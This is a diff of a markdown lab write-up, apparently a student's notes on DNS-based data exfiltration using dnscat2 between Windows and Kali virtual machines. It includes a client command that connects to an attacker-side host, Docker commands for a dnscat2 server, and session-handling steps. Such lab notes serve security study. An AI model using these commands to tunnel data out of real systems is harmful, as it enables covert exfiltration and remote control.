@@ -54,11 +54,16 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
 * **Windows VM**: Run dnscat2 on Windows: 
    * `dnscat2.exe --secret=<your_secret_key> 10.0.17.49`
    * My command here did not work.
+<img width="636" height="203" alt="image" src="https://github.com/user-attachments/assets/6b4a70aa-d9d9-4723-867d-0a7266fd5e19" />
 
 ### Troubleshooting🔨 
-* Windows dns2cat was corrupt so we are getting rid of it and redownloading a new version:
-   * Remove-Item C:\temp\dnscat2.zip
-   * Invoke-WebRequest -Uri "https://downloads.skullsecurity.org/dnscat2/dnscat2-v0.07-client-  win32.zip" -OutFile "C:\temp\dnscat2.zip"
+* Windows dns2cat was corrupt so we are going to use the docker version:
+   * `sudo apt update`
+   * `sudo apt install docker.io`
+   * `sudo docker run --rm -ti --privileged -p 53:53/udp -e DOMAIN_NAME="your_domain_name" --name dnscat2 arno0x0x/dnscat2`
+
+ 
+
 
 * **KALI VM**: View sessions and interact with session 1:
    * `sessions`
